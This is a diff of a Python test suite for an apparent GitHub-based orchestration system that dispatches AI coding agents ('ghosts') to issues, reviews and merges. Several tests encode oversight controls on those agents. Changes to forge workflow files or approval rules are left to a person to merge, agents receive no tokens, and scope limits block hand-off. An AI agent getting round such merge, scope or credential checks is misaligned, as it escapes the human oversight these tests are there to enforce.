@@ -1,6 +1,8 @@
 """Carrying out a plan (act.py) and the work run's own steps (work.py)."""
 
+import contextlib
 import io
+import dataclasses
 import json
 import os
 import shutil
@@ -20,7 +22,8 @@ from fake_github import BOT, CONTROL, EPOCH, NOW, SHA, SHA2, TIP, FakeGitHub
 
 import act
 import work
-from agentlib import config, handoff, handoffnote, ladder, leadtickets, markers, mergequeue, runtime, starts, unstick, verdict
+from agentlib import envfit  # noqa: E402
+from agentlib import config, handoff, handoffnote, ladder, leadtickets, markers, mergequeue, repohome, runtime, starts, unstick, verdict
 from agentlib.github import ACTIONS_BOT, GitHubError
 
 
@@ -46,6 +49,15 @@ class Act(ActorFixture, unittest.TestCase):
         comments = [{"body": entry[3], "user": {"login": ACTIONS_BOT}} for entry in self.control.did("comment")]
         return markers.run_entries(comments, ACTIONS_BOT)
 
+    def test_a_start_vector_asked_for_is_answered_once_its_run_exists(self):
+        ask = "vra_" + "a" * 24
+        self.actor.run({"actions": [self.work_action(vector_ask=ask)]})
+        self.assertEqual(self.actor.ask_outcomes, [{"id": ask, "result": "done", "line": "A ghost has started on it."}])
+        self.actor.ask_outcomes.clear()
+        with mock.patch.object(self.control, "dispatch", side_effect=GitHubError(500, "POST", "/x", "no")):
+            self.actor.run({"actions": [self.work_action(vector_ask=ask)]})
+        self.assertEqual(self.actor.ask_outcomes, [], "no run: the ask stays open for the next tick")
+
     def test_a_start_is_written_down_then_marked_then_dispatched(self):
         with mock.patch.dict(os.environ, {"GITHUB_RUN_ID": str(fx.TICK_RUN)}):
             self.actor.run({"actions": [self.work_action()]})
@@ -62,9 +74,9 @@ class Act(ActorFixture, unittest.TestCase):
         nonce = inputs.pop("nonce")
         self.assertRegex(nonce, r"^[0-9a-f]{32}$")
         self.assertIn(f"nonce={nonce} ", self.control.did("comment")[0][3].split("\n")[1])
-        self.assertEqual(inputs, {"repo": "app", "issue": "7", "mode": "new", "pr": "", "attempt": "2", "reason": "", "runner": "acme-lab", "review_runner": "acme-lab",
-                                  "account": "2", "tries": "1", "timeout_minutes": "90", "epoch": EPOCH, "task_hash": TASK, "session_anchor": "", "create_acts": "", "google_accounts": "", "round": "",
-                                  "prior": "", "family": "", "sandbox": "", "arch": "", "shell": ""})
+        self.assertEqual(inputs, {"repo": "app", "issue": "7", "subject": "", "mode": "new", "pr": "", "attempt": "2", "reason": "", "runner": "acme-lab", "review_runner": "acme-lab",
+                                  "account": "2", "tries": "1", "timeout_minutes": "90", "epoch": EPOCH, "task_hash": TASK, "session_anchor": "", "create_acts": "", "google_accounts": "",
+                                  "prior": "", "family": "", "sandbox": "", "arch": "", "shell": "", "model": "", "effort": ""})
         self.assertEqual(self.actor.failed, 0)
         self.assertTrue(order)
 
@@ -76,7 +88,9 @@ class Act(ActorFixture, unittest.TestCase):
         with mock.patch.dict(os.environ, {"GITHUB_RUN_ID": str(fx.TICK_RUN)}):
             self.actor.run({"actions": [self.work_action(reason="resume", resume={"prior": prior})]})
         ((_, _workflow, _ref, inputs),) = self.control.did("dispatch")
-        self.assertEqual((inputs["round"], inputs["prior"], inputs["reason"]), ("2", prior, "resume"))
+        # Its round, 2, follows from the prior (work.py `round_of`); `round` is no input of work.yml's now.
+        self.assertEqual((work.round_of("", inputs["prior"]), inputs["prior"], inputs["reason"]), (2, prior, "resume"))
+        self.assertNotIn("round", inputs)
 
         sent = {name: value for name, value in inputs.items() if name != "nonce"}
         self.assertIn(f"inputs={starts.inputs_digest(sent)} ", self.control.did("comment")[0][3].split("\n")[1] + " ")
@@ -93,14 +107,14 @@ class Act(ActorFixture, unittest.TestCase):
         with mock.patch.dict(os.environ, {"GITHUB_RUN_ID": str(fx.TICK_RUN)}):
             self.actor.run({"actions": [self.work_action(resume={"prior": prior})]})
         ((_, _workflow, _ref, inputs),) = self.control.did("dispatch")
-        self.assertEqual((inputs["round"], inputs["prior"]), ("", ""))
+        self.assertEqual((inputs.get("round"), inputs["prior"]), (None, ""))
 
     def test_a_saved_fix_dispatches_its_exact_archive_at_round_two(self):
         prior = f"501.5011.{'e' * 64}.{SHA}.{TIP}.none"
         with mock.patch.dict(os.environ, {"GITHUB_RUN_ID": str(fx.TICK_RUN)}):
             self.actor.run({"actions": [self.work_action(mode="fix", pr=12, label_number=12, reason="resume", resume={"prior": prior})]})
         ((_, _, _, inputs),) = self.control.did("dispatch")
-        self.assertEqual((inputs["mode"], inputs["pr"], inputs["round"], inputs["prior"]), ("fix", "12", "2", prior))
+        self.assertEqual((inputs["mode"], inputs["pr"], work.round_of("", inputs["prior"]), inputs["prior"]), ("fix", "12", 2, prior))
 
     def test_the_work_actions_session_anchor_is_an_input_of_the_run(self):
         """The planner's anchor of the work goes to the run, bound by the start
@@ -115,17 +129,45 @@ class Act(ActorFixture, unittest.TestCase):
         self.assertIn(f"inputs={starts.inputs_digest(sent)} ", self.control.did("comment")[0][3].split("\n")[1] + " ")
         self.assertNotEqual(starts.inputs_digest(sent), starts.inputs_digest({**sent, "session_anchor": "lead:" + "e" * 32}))
 
-    def test_a_stale_branch_is_removed_before_the_dispatch_and_said_in_the_ledger(self):
-        """The planner's `stale_branch` is removed, only while it is
-        still at the closed pull request's head, before the run is started."""
+    def test_a_stale_branch_is_kept_and_carried_on_and_said_in_the_ledger(self):
+        """No work is lost (agentlib/stoppedwork.py): the planner's
+        `stale_branch` is no longer deleted before the run; the run carries
+        on from it. Until 2026-12-12 it was removed here."""
         self.write.branches[("app", "agent/issue-7")] = SHA
         stale = {"branch": "agent/issue-7", "sha": SHA, "pr": 12}
         self.actor.run({"actions": [self.work_action(stale_branch=stale)]})
-        self.assertEqual([e[0] for e in self.write.log], ["delete_branch", "add_labels", "remove_label"])
-        self.assertEqual(self.write.did("delete_branch"), [("delete_branch", "app", "agent/issue-7")])
-        self.assertIn("removes agent/issue-7 at aaaaaaaaaaaa, left over from pull request #12", self.control.did("comment")[0][3])
+        self.assertEqual([e[0] for e in self.write.log], ["add_labels", "remove_label"])
+        self.assertEqual(self.write.did("delete_branch"), [])
+        self.assertIn("carries on from agent/issue-7 at aaaaaaaaaaaa, kept from pull request #12", self.control.did("comment")[0][3])
         self.assertEqual(len(self.control.did("dispatch")), 1)
         self.assertEqual(self.actor.failed, 0)
+
+    def test_the_branch_of_a_change_that_was_sent_back_goes_before_its_next_attempt(self):
+        """Its one commit is the lab merge queue's, which no attempt can hand over as its own; it stays on the closed pull
+        request, where the run takes the change from (work.py `came_back`)."""
+        for restart in (False, True):
+            with self.subTest(restart=restart):
+                self.setUp()
+                self.write.branches[("app", "agent/issue-7")] = SHA
+                stale = {"branch": "agent/issue-7", "sha": SHA, "pr": 12, "shipped": True}
+                self.actor.run({"actions": [self.work_action(stale_branch=stale, **({"restart": {"pr": 11, "branch": "agent/issue-7"}, "ledger_mode": "restart"} if restart else {}))]})
+                self.assertEqual(self.write.did("delete_branch"), [("delete_branch", "app", "agent/issue-7")])
+                self.assertIn("carries on the approved change of pull request #12, which was sent back", self.control.did("comment")[0][3])
+                self.assertEqual(len(self.control.did("dispatch")), 1)
+
+    def test_a_sent_back_branch_somebody_pushed_to_stays_and_one_that_cannot_go_starts_nothing(self):
+        stale = {"branch": "agent/issue-7", "sha": SHA, "pr": 12, "shipped": True}
+        self.write.branches[("app", "agent/issue-7")] = SHA2
+        self.actor.run({"actions": [self.work_action(stale_branch=stale)]})
+        self.assertEqual((self.write.did("delete_branch"), len(self.control.did("dispatch"))), ([], 1))
+        self.setUp()
+        self.write.branches[("app", "agent/issue-7")] = SHA
+
+        def refuse(*_a):
+            raise act.GitHubError(502, "DELETE", "git/refs", "Bad Gateway")
+        self.write.delete_branch = refuse
+        self.actor.run({"actions": [self.work_action(stale_branch=stale)]})
+        self.assertEqual((self.control.did("dispatch"), self.control.did("comment")), ([], []), "no start is written down either")
 
     def test_a_stale_branch_that_moved_or_is_not_the_issues_is_kept(self):
         for branch, sha, at in (("agent/issue-7", SHA, SHA2), ("agent/issue-8", SHA, SHA), ("agent/issue-7", "nope", "nope")):
@@ -135,11 +177,11 @@ class Act(ActorFixture, unittest.TestCase):
             self.assertEqual(write.did("delete_branch"), [], (branch, sha, at))
             self.assertEqual(len(control.did("dispatch")), 1, "the run still starts, on the branch as it is")
 
-    def test_a_clean_restart_closes_the_old_pull_request_and_starts_from_scratch(self):
+    def test_a_restart_closes_the_old_pull_request_and_keeps_its_branch(self):
         action = self.work_action(mode="new", ledger_mode="restart", reason="restart", attempt=4, restart={"pr": 12, "branch": "agent/issue-7"})
         self.actor.run({"actions": [action]})
-        self.assertEqual([e[0] for e in self.write.log], ["comment", "close_pull", "delete_branch", "add_labels", "remove_label"])
-        self.assertIn("starting the issue again from scratch, once", self.write.did("comment")[0][3])
+        self.assertEqual([e[0] for e in self.write.log], ["comment", "close_pull", "add_labels", "remove_label"], "the branch and its commits are kept")
+        self.assertIn("starting the issue again, once, on the same branch: its commits are kept", self.write.did("comment")[0][3])
         (line,) = self.ledger_lines()
         self.assertEqual(line["mode"], "restart", "so it is counted as the one restart")
         self.assertEqual((self.control.did("dispatch")[0][3]["mode"], self.control.did("dispatch")[0][3]["reason"]), ("new", "restart"))
@@ -178,6 +220,17 @@ class Act(ActorFixture, unittest.TestCase):
             self.assertEqual(len(markers.WorkItem(lines).starts), 0, failing)
             self.assertEqual(actor.failed, 1)
 
+    def test_a_start_whose_line_may_or_may_not_be_kept_is_not_made_and_takes_no_other_start_back(self):
+        """A cancel takes back the newest start still standing (markers.WorkItem): one written for a line that is not there
+        would take back an earlier start, which ran."""
+        review = {"type": "review", "repo": "app", "pr": 12, "sha": SHA, "runner": "acme-lab", "account": 1, "task_hash": TASK, "epoch": EPOCH, "why": "green"}
+        for action in (self.work_action(), review):
+            write, control = FakeGitHub(), FakeGitHub()
+            actor = act.Actor(fx.cfg(), write, control, "main")
+            with mock.patch.object(act.ledgerwrite, "append", side_effect=act.ledgerwrite.NotWritten("no answer", maybe=True)) as append:
+                actor.run({"actions": [action]})
+            self.assertEqual((append.call_count, control.did("dispatch"), write.log, actor.failed), (1, [], [], 1))
+
     def test_a_review_is_written_down_before_it_is_started(self):
         review = {"type": "review", "repo": "app", "pr": 12, "sha": SHA, "runner": "acme-lab", "account": 1, "task_hash": TASK, "epoch": EPOCH, "why": "green"}
         with mock.patch.dict(os.environ, {"GITHUB_RUN_ID": str(fx.TICK_RUN)}):
@@ -215,6 +268,19 @@ class Act(ActorFixture, unittest.TestCase):
         self.assertEqual((line["kind"], line["issue"], line["epoch"]), ("stale", 7, EPOCH))
         self.assertIn(("remove_label", "app", 12, "agent-working"), self.write.log)
 
+    def test_a_start_whose_run_ended_at_its_start_check_is_taken_back(self):
+        asked = {"type": "refused_start", "repo": "app", "number": 7, "issue": 7, "epoch": EPOCH, "run": 901, "why": "x"}
+        self.actor.run({"actions": [asked]})
+        (line,) = self.ledger_lines()
+        self.assertEqual((line["kind"], line["issue"], line["epoch"], line["work"], line["round"]), ("cancel", 7, EPOCH, 901, 0))
+        self.assertEqual([e[0] for e in self.write.log], ["remove_label", "comment"])
+        self.assertIn("does not count", self.write.log[1][3])
+        # The label won't come off: no line, so the next tick does it again.
+        self.setUp()
+        self.write.fail["remove_label"] = GitHubError(502, "DELETE", "x", "bad gateway")
+        self.actor.run({"actions": [asked]})
+        self.assertEqual(self.ledger_lines(), [])
+
     def test_a_parked_run_answered_by_a_person_is_refunded_then_unblocked(self):
         # docs/how-it-works.md, "A parked run": the refund line first, naming the parked run; then the label; then one comment.
         self.actor.run({"actions": [{"type": "unpark", "repo": "app", "number": 7, "issue": 7, "epoch": EPOCH, "run": 2_000_123, "question": 41,
@@ -229,6 +295,15 @@ class Act(ActorFixture, unittest.TestCase):
         self.actor.run({"actions": [{"type": "unpark", "repo": "app", "number": 7, "issue": 7, "epoch": EPOCH, "run": 2_000_123, "question": 41,
                                      "attempt": 1, "refund": False, "why": "x"}]})
         self.assertEqual(self.ledger_lines(), [])
+
+    def test_a_run_parked_on_a_trial_is_carried_on_with_no_numbers_on_the_ticket(self):
+        self.actor.run({"actions": [{"type": "unpark", "repo": "app", "number": 7, "issue": 7, "epoch": EPOCH, "run": 2_000_123, "question": 0,
+                                     "attempt": 1, "refund": True, "why": "x", "by": "the scorecard"}]})
+        (line,) = self.ledger_lines()
+        self.assertEqual((line["kind"], line["parked"]), ("refund", 2_000_123))
+        self.assertEqual([e[0] for e in self.write.log], ["remove_label", "comment"])
+        self.assertIn("The trial this ticket waited for is scored", self.write.log[1][3])
+        self.assertNotIn("Q-0", self.write.log[1][3])
 
     def test_a_parked_question_that_ended_is_refunded_and_goes_to_the_coordinator(self):
         self.actor.run({"actions": [{"type": "parked_ended", "repo": "app", "number": 7, "issue": 7, "epoch": EPOCH, "run": 2_000_123, "question": 41,
@@ -331,6 +406,36 @@ class Act(ActorFixture, unittest.TestCase):
         (rec,) = mergequeue.records(self.write.did("comment")[0][3])
         self.assertEqual((rec["op"], rec["sha"], rec["by"]), ("enqueue", SHA, "tick"))
 
+    def test_a_change_of_what_the_lab_forge_runs_is_a_persons_to_merge_in_any_repository(self):
+        """2026-12-22: a first file in .forgejo or .gitea turns every workflow in .github off there."""
+        for file, merges in (({"filename": ".gitea/workflows/README.md"}, 0), ({"filename": "ci.yml", "previous_filename": ".forgejo/workflows/ci.yml"}, 0),
+                             ({"filename": ".Gitea"}, 0), ({"filename": "src/a.py"}, 1)):
+            with self.subTest(file=file):
+                self.setUp()
+                self.write.pulls[("app", 12)] = fx.pull(12, 7)
+                self.write.files[("app", 12)] = [file]
+                self.actor.run({"actions": [self.merge_action()]})
+                self.assertEqual(len(self.write.did("merge")), merges)
+                if not merges:
+                    self.assertIn("it changes what the lab forge runs", self.actor.results[0][2])
+        self.setUp()
+        self.write.pulls[("app", 12)] = fx.pull(12, 7)
+        self.write.fail["pull_files"] = GitHubError(502, "GET", "files", "bad gateway")
+        self.actor.run({"actions": [self.merge_action()]})
+        self.assertEqual(self.write.did("merge"), [], "unread, it waits")
+
+    def test_a_file_that_decides_who_may_approve_in_another_repository_is_a_persons_to_merge(self):
+        for file, merges in (({"filename": "who/rules.py"}, 0), ({"filename": "x.py", "previous_filename": "who/rules.py"}, 0), ({"filename": "who/other.py"}, 1)):
+            with self.subTest(file=file):
+                self.setUp()
+                self.actor.cfg = dataclasses.replace(self.actor.cfg, review_person_merges={"app": ("who/rules.py",)})
+                self.write.pulls[("app", 12)] = fx.pull(12, 7)
+                self.write.files[("app", 12)] = [file]
+                self.actor.run({"actions": [self.merge_action()]})
+                self.assertEqual(len(self.write.did("merge")), merges)
+                if not merges:
+                    self.assertIn("decides who may approve", self.actor.results[0][2])
+
     def test_in_the_control_repository_act_never_merges_directly(self):
         self.assertEqual(self.control_merge(queue=False), [])
         self.assertEqual(self.write.did("comment"), [])
@@ -376,9 +481,9 @@ class Act(ActorFixture, unittest.TestCase):
         self.assertEqual(self.write.did("merge") + self.write.did("add_labels"), [])
         self.assertIn("its head moved while its files were read", self.actor.results[0][2])
 
-    def test_outside_the_control_repository_act_reads_no_files(self):
+    def test_outside_the_control_repository_a_closed_path_there_is_no_ones(self):
         self.write.pulls[("app", 12)] = fx.pull(12, 7)
-        self.write.fail["pull_files"] = AssertionError("read only in the control repository")
+        self.write.files[("app", 12)] = [{"filename": "scripts/work.py"}]
         self.actor.run({"actions": [self.merge_action()]})
         self.assertEqual(len(self.write.did("merge")), 1)
         self.write.log.clear()
@@ -405,11 +510,12 @@ class Act(ActorFixture, unittest.TestCase):
             {"type": "launch_missiles", "repo": "app", "number": 1, "why": "x"},
         ]}
         self.actor.run(plan)
-        self.assertEqual([r[0] for r in self.actor.results][:6], ["cleared stale label", "marked stuck", "merge failed", "started work", "started review", "started schedule"])
+        self.assertEqual([r[0] for r in self.actor.results][:6], ["cleared stale label", "marked stuck", "started work", "started review", "started schedule", "merge failed"],
+                         "the starts before the merges (tests/test_act_in_time.py)")
         dispatched = self.control.did("dispatch")
         self.assertEqual([d[1] for d in dispatched], ["work.yml", "review.yml", "schedule.yml"])
         self.assertEqual(dispatched[1][3]["task_hash"], TASK)
-        self.assertEqual(self.actor.failed, 2, "the failed merge and the unknown action")
+        self.assertEqual(self.actor.failed, 1, "the failed merge; an unknown action is skipped, never a failure (tests/test_act_handlers.py)")
 
     def test_without_a_write_token_only_dispatches_happen(self):
         actor = act.Actor(fx.cfg(), None, self.control, "main")
@@ -425,6 +531,8 @@ ENV = {
     "IN_REPO": "app", "IN_ISSUE": "7", "IN_MODE": "new", "IN_PR": "", "IN_ATTEMPT": "1", "IN_REASON": "", "IN_RUNNER": "acme-lab",
     "IN_REVIEW_RUNNER": "acme-lab", "IN_ACCOUNT": "1", "IN_TRIES": "1", "IN_TIMEOUT_MINUTES": "90", "IN_EPOCH": EPOCH, "IN_TASK_HASH": TASK, "PATH": REAL_PATH,
     "LEAD_SCOPE": "none",
+    # A job at GitHub, as its Actions say (its run artifacts are deleted: agentlib/keptverdict.py `none_here`).
+    "GITHUB_SERVER_URL": "https://github.com",
 }
 NEW = {"repo": "app", "issue": 7, "mode": "new", "pr": None, "attempt": 1, "reason": "", "runner": "acme-lab", "review_runner": "acme-lab", "epoch": EPOCH,
        "task_hash": TASK, "account": 1, "tries": 1, "timeout_minutes": 90, "session_anchor": "", "round": 1, "prior": "", "branch": "agent/issue-7",
@@ -493,6 +601,11 @@ class WorkBase(unittest.TestCase):
         seed = os.path.join(self.tmp.name, "seed")
         bare = os.path.join(self.tmp.name, "remote.git")
         sh(self.tmp.name, "init", "-q", "--bare", bare)
+        # What a push starts in the repository that receives it: git's tidying, detached, whose objects/maintenance.lock
+        # comes and goes under a test that copies the folder (2026-12-26, test_git_mirror_clone in the merge line).
+        # In the repository's own config: run_suite's GIT_QUIET is in the environment, which GIT_ENV leaves behind.
+        for key, value in (("receive.autogc", "false"), ("maintenance.auto", "false"), ("gc.auto", "0")):
+            sh(bare, "config", key, value)
         sh(self.tmp.name, "init", "-q", "-b", "main", seed)
         commit(seed, ".github/workflows/ci.yml", "name: ci\n")
         for n in range(commits - 1):
@@ -533,6 +646,54 @@ class FixContextChecks(WorkBase):
         self.assertIn("log of job 5", told)
         self.assertNotIn("old-e2e", told)
         self.assertNotIn("log of job 6", told)
+
+    def test_on_the_lab_forge_a_failed_run_of_its_push_in_the_working_copy_is_told_with_its_log(self):
+        """The engine's change on the forge is tested in the working copy (forgechecks.py `working_red`)."""
+        pull = self.gh.add_pull("app", 12, 7)
+        asked = []
+        red = {"id": 40, "name": "lab-checks.yml / Unit tests (push)", "status": "completed", "conclusion": "failure", "app": {"slug": "github-actions"},
+               "check_suite": {"id": None}, "output": {"title": "failed in the working copy", "summary": None, "text": None}}
+        self.gh.working_red = lambda owner, name, sha, branch: asked.append((name, sha, branch)) or [red]
+        inputs = dict(NEW, mode="fix", pr=12)
+        self.assertNotIn("Unit tests", work.fix_context(fx.cfg(), self.gh, inputs, "t"), "a pull request of the same repository: never asked")
+        self.assertEqual(asked, [])
+        pull["head"] = {**pull["head"], "forge_repo": "acme-work/app"}
+        told = work.fix_context(fx.cfg(), self.gh, inputs, "t")
+        self.assertIn("lab-checks.yml / Unit tests (push)", told)
+        self.assertIn("log of job 40", told)
+        self.assertEqual({a[2] for a in asked}, {pull["head"]["ref"]})
+
+    def test_a_cancelled_check_is_not_among_the_failing(self):
+        self.gh.add_pull("app", 12, 7)
+        self.gh.checks[("app", SHA)] = [fx.check("lint", conclusion="failure", id=5), fx.check("unit", conclusion="cancelled", id=6)]
+        inputs = dict(NEW, mode="fix", pr=12)
+        told = work.fix_context(fx.cfg(), self.gh, inputs, "t")
+        self.assertIn("lint", told)
+        self.assertNotIn("unit", told)
+        self.gh.checks[("app", SHA)] = [fx.check("lint", conclusion="failure", id=5), fx.check("lint", conclusion="cancelled", id=6)]
+        self.assertNotIn("log of job 6", work.fix_context(fx.cfg(), self.gh, inputs, "t"), "another workflow's job of the same name")
+        self.gh.checks[("app", SHA)] = [fx.check("lint"), fx.check("unit", conclusion="cancelled", id=6)]
+        told = work.fix_context(fx.cfg(), self.gh, inputs, "t")
+        self.assertNotIn("These checks failed", told)
+        self.assertIn("cancelled both times", told)
+        self.assertIn("unit", told)
+
+    def test_a_failure_in_the_merge_queue_is_told_though_the_head_is_green(self):
+        """control#3770: every check of the head was green, so the run was told
+        nothing was wrong, "change nothing and stop"."""
+        self.gh.add_pull("app", 12, 7)
+        queue = "4" * 40
+        self.gh.checks[("app", SHA)] = [fx.check()]
+        self.gh.checks[("app", queue)] = [fx.check("Unit tests", conclusion="failure", id=77)]
+        reason = f"checks failed on its queue commit 44444444 (main and this one): Unit tests=FAILURE \u2014 https://github.com/x-work/app/commit/{queue}/checks"
+        self.gh.comment_map[("app", 12)] = [fx.comment(mergequeue.record("enqueue", sha=SHA), id=1, at=fx.ago(minutes=9)),
+                                            fx.comment(mergequeue.record("dequeued", sha=SHA, reason=reason), user="q[bot]", id=2, at=fx.ago(minutes=5))]
+        told = work.fix_context(config.parse(fx.BUSINESS + 'merge_queue:\n  app: "q[bot]"\n'), self.gh, dict(NEW, mode="fix", pr=12), "t")
+        self.assertIn(reason, told)
+        self.assertIn("log of job 77", told)
+        self.assertIn("merge `main` in first", told)
+        self.assertNotIn("change nothing and stop", told)
+        self.assertIn("change nothing and stop", work.fix_context(fx.cfg(), self.gh, dict(NEW, mode="fix", pr=12), "t"), "a record by no one it knows")
 
 
 class WorkInputs(WorkBase):
@@ -685,8 +846,13 @@ class WorkClone(WorkBase):
         sh(self.seed, "checkout", "-q", "-b", "agent/issue-7")
         left = commit(self.seed, "src/half.py")
         sh(self.seed, "push", "-q", self.bare, "agent/issue-7")
-        _dest, base, earlier = self.clone()
-        self.assertEqual((base, earlier), (left, True))
+        dest, base, earlier = self.clone()
+        # It carries on from the branch's tip, but counts from where the
+        # branch left the default branch, so every check and the reviewer
+        # cover the carried commits too (agentlib/stoppedwork.py).
+        self.assertEqual((base, earlier), (self.remote_sha("main"), True))
+        self.assertEqual(sh(dest, "rev-parse", "HEAD"), left)
+        self.assertEqual(sh(dest, "rev-list", "--count", f"{base}..HEAD"), "1")
 
     def test_a_fix_run_starts_from_the_pull_request_head(self):
         self.remote()
@@ -696,6 +862,22 @@ class WorkClone(WorkBase):
         dest, base, _ = self.clone(FIX, pr_head=head)
         self.assertEqual(base, head)
         self.assertEqual(sh(dest, "rev-parse", "origin/main"), self.remote_sha("main"))
+
+    def test_on_the_forge_the_commits_come_from_the_pull_request_itself(self):
+        """Its branch is in the working copy, another repository: only `refs/pull/<n>/head` is here, closed or not."""
+        self.remote()
+        sh(self.seed, "checkout", "-q", "-b", "agent/issue-7")
+        first, left = commit(self.seed, "src/half.py"), commit(self.seed, "src/other.py")
+        sh(self.seed, "push", "-q", self.bare, "HEAD:refs/pull/12/head")
+        dest, base, earlier = self.clone(pull=(12, left))
+        self.assertEqual((base, earlier, sh(dest, "rev-parse", "HEAD")), (self.remote_sha("main"), True, left))
+        self.assertEqual(sh(dest, "rev-list", "--count", f"{base}..HEAD"), "2")
+        shutil.rmtree(os.path.join(self.tmp.name, "agent-area"))
+        self.assertEqual(self.clone(FIX, pr_head=left, pull=(12, left))[1], left)
+        for pull in ((12, first), (13, left)):
+            shutil.rmtree(os.path.join(self.tmp.name, "agent-area"))
+            with self.assertRaises(SystemExit):
+                self.clone(pull=pull)
 
     def test_a_fix_run_stops_if_the_pull_request_moved_or_its_branch_is_gone(self):
         self.remote()
@@ -719,9 +901,12 @@ class WorkClone(WorkBase):
         self.assertEqual((self.outputs["status"], self.outputs["base_sha"], self.outputs["default_branch"]), ("ready", self.remote_sha("main"), "main"))
         area = os.path.join(self.tmp.name, "unpacked")
         handoff.unpack(os.path.join(self.tmp.name, "agent-in.tar"), area)
-        self.assertEqual(sorted(os.listdir(area)), ["control", "effective-scope.txt", "prompt.md", "repo", "ticket.json"])
+        self.assertEqual(sorted(os.listdir(area)), ["control", "effective-scope.txt", "opened.json", "prompt.md", "repo", "started-from.txt", "ticket.json"])
         with open(os.path.join(area, "effective-scope.txt")) as handle:
             self.assertEqual(handle.read(), "none")
+        with open(os.path.join(area, "opened.json")) as handle:
+            self.assertEqual(json.load(handle), {"opened": [], "behaviour": False, "published": False, "default_branch": "main", "lead_scope": "none",
+                                                  "quick_scope": None}, "a private repository: carried work may be repaired")
         self.assertEqual(sorted(os.listdir(os.path.join(area, "repo"))), [".git"])
         # The ticket as the prompt gives it, for the run step to send once (docs/sessions.md, "The ticket a ghost was given").
         with open(os.path.join(area, "ticket.json")) as handle:
@@ -729,11 +914,25 @@ class WorkClone(WorkBase):
         self.assertEqual((ticket["title"], ticket["contract"]), ("Parser crashes on empty input", None))
         self.assertTrue(os.path.isfile(os.path.join(area, "control", "scripts", "work.py")))
         self.assertTrue(os.path.isfile(os.path.join(area, "control", "business.yml")))
+        self.assertEqual(os.path.isfile(os.path.join(area, "control", "projects.yml")), os.path.isfile(os.path.join(config.repo_root(), "projects.yml")),
+                         "where a repository lives goes with the settings (tests/test_packed_settings.py)")
         with open(os.path.join(area, "prompt.md")) as handle:
             self.assertIn("Parser crashes on empty input", handle.read())
         packed = subprocess.run(["tar", "-xOf", os.path.join(self.tmp.name, "agent-in.tar")], capture_output=True).stdout
         self.assertNotIn(b"read-token-value", packed, "no token anywhere in what the agent gets")
         self.assertEqual(self.gh.log, [], "preparing changes nothing on GitHub")
+
+    def test_what_the_store_must_know_of_the_run_is_said_only_with_the_switch(self):
+        """docs/sessions.md, "What a run may read of earlier runs"."""
+        self.prepare()
+        self.assertEqual(self.outputs["run_words"], "")
+
+    def test_with_the_switch_prepare_says_it(self):
+        self.gh.issue_history = lambda org, repo, number: [{"event": "labeled", "label": {"name": "agent-ready"}}]
+        with mock.patch.object(work.config, "load", lambda path=None: dataclasses.replace(fx.cfg(clone_depth=3), sessions_run_words=True)):
+            self.prepare()
+        said = json.loads(self.outputs["run_words"])
+        self.assertEqual((said["powers"], said["took_up"], said["facts"]["never_lab"], said["facts"]["author"]), ([], [], True, True))
 
     def test_prepare_says_the_repositorys_arch_for_the_model_jobs_label(self):
         """`amd64` for a repository projects.yml does not mark `arch: any`:
@@ -797,6 +996,17 @@ class WorkClone(WorkBase):
         with open(os.path.join(area, "prompt.md")) as handle:
             self.assertIn("may touch only `src/parser.py`, `tests/**`, no high-risk path, and at most 120 changed lines", handle.read())
 
+    def test_prepare_adds_what_vector_gave_a_lead_ticket_since(self):
+        self.lead_line()
+        with mock.patch.object(work, "granted_for", return_value=["test/parser.test.ts"]), \
+             mock.patch.object(work, "effective_scope", return_value=work.effectivescope.Scope("c" * 64, "why", "A new test/last-line.test.ts passes")):
+            self.prepare()
+        self.assertEqual(json.loads(self.outputs["lead_scope"])["paths"], ["src/parser.py", "tests/**", "test/parser.test.ts", "test/last-line.test.ts"])
+        area = os.path.join(self.tmp.name, "unpacked")
+        handoff.unpack(os.path.join(self.tmp.name, "agent-in.tar"), area)
+        with open(os.path.join(area, "prompt.md")) as handle:
+            self.assertIn("`test/parser.test.ts`, `test/last-line.test.ts`, no high-risk path", handle.read(), "the ghost is told so")
+
     def test_prepare_says_none_for_any_other_issue(self):
         self.prepare()
         self.assertEqual(self.outputs["lead_scope"], "none")
@@ -843,6 +1053,19 @@ class WorkClone(WorkBase):
         with mock.patch.object(work, "same_task", lambda task, inputs: True):  # the task as the planner handed it over
             self.prepare()
         self.assertEqual(self.outputs["lead_scope"], "unreadable")
+        # Its commits would be refused, so no writer starts.
+        self.assertEqual(self.outputs["status"], "scope_unreadable")
+        self.assertFalse(os.path.exists(os.path.join(self.tmp.name, "agent-in.tar")), "nothing is handed to a writer")
+
+    def test_a_run_for_arm64_of_a_repository_that_builds_on_amd64_alone_fetches_nothing(self):
+        """projects.yml may have changed since its start. It is said here, not by its tests failing somewhere (docs/how-it-works.md, "Which machine there")."""
+        with mock.patch.object(work, "remote_url", side_effect=AssertionError("fetched")):
+            self.env(GH_TOKEN="read-token-value", IN_MACHINE="arm64")
+            self.assertEqual(work.prepare(), 0)
+        self.assertEqual(self.outputs["status"], "wrong_machine")
+        self.assertFalse(os.path.exists(os.path.join(self.tmp.name, "agent-in.tar")), "nothing is handed to a writer")
+        self.prepare(IN_MACHINE="arm64", IN_ARCH="any")
+        self.assertEqual(self.outputs["status"], "ready", "a proof run is one a person asked for there")
 
     def test_a_ledger_that_cannot_be_read_hands_nothing_to_an_agent(self):
         self.lead_line()
@@ -858,6 +1081,33 @@ class WorkPrompt(WorkBase):
     def prompt(self, inputs=NEW, **kwargs):
         return work.build_prompt(fx.cfg(), self.gh, inputs, "main", self.gh.issue("acme", "app", 7), **kwargs)
 
+    def test_the_self_check_arm_names_the_four_reasons(self):
+        """agentlib/selfcheck.py: only a ticket in the arm is told; off by default."""
+        heading = "## Before you hand in: the reviewer's four most common reasons"
+        self.assertNotIn(heading, self.prompt())
+        on = work.build_prompt(fx.cfg(selfcheck_percent=100), self.gh, NEW, "main", self.gh.issue("acme", "app", 7))
+        self.assertIn(heading, on)
+        self.assertIn("Your tests fail without your change", on)
+
+    def test_the_brief_names_the_search_and_the_older_history(self):
+        """`lookup_text`: the search only where the business has one; no page is promised."""
+        cfg = fx.cfg()
+        plain = work.lookup_text(cfg)
+        self.assertNotIn("/search?", plain)
+        self.assertIn("git fetch -q --no-tags --depth=2147483647 origin HEAD", plain)
+        self.assertIn(plain, self.prompt())
+        searching, issue = dataclasses.replace(cfg, schedule_search_url="http://search.example:8080"), self.gh.issue("acme", "app", 7)
+        with_search = work.lookup_text(searching)
+        self.assertIn(with_search, work.build_prompt(searching, self.gh, NEW, "main", issue))
